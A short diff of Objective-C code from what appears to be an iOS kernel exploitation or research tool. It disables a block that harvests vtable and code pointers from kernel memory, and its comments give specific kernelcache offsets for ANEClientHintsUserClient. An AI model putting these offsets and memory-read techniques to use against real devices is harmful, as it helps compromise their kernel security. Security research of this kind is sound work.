@@ -1981,12 +1981,9 @@ typedef struct {
             @"ROUTE-B %@ window chase %lu targets (%lu read-fails)", tag,
             (unsigned long)targets.count, (unsigned long)winFails]];
         // beta96: THE REAL VTABLES. Kernelcache RE (offline, capstone):
-        // beta118: BLOCK GATED OFF -- fully decoded (fileoff-encoded code
-        // ptrs + gMetaClass ref), harvest=271 every boot, zero uc hits,
-        // 288 reads + up to 64 emits in the bomb zone. Re-enable with
-        // kRouteBVTregBlock = YES for a forensic pass.
+        // beta118: BLOCK GATED OFF (decoded; harvest=271 constant; 288
+        // reads in the bomb zone). Re-enable for a forensic pass.
         static const BOOL kRouteBVTregBlock = NO;
-        if (kRouteBVTregBlock) {
         //   - ctor @0x8d7dfcc builds ANEClientHintsUserClient's MetaClass
         //     at gMetaClass 0xb7cc5e8 (name string @0x7453b4a confirmed)
         //     and stores signed vtables 0x8024160 / 0x80247e0;
@@ -1998,7 +1995,9 @@ typedef struct {
         //   The task scan checked vtables 0x8024208/0x8023c18 -- WRONG
         //   heads, which is why the 2-hop dive missed. Dump the runtime
         //   state of all three regions and harvest TEXT_EXEC pointers.
-        {
+        // (beta118: the bare '{' that opened this block was replaced by
+        // the kRouteBVTregBlock gate above.)
+        if (kRouteBVTregBlock) {
             uint64_t vtLo = self.slide + 0xfffffe0008024000ULL;
             uint64_t vtHi = vtLo + 0x900;
             NSUInteger vtHarvest = 0;
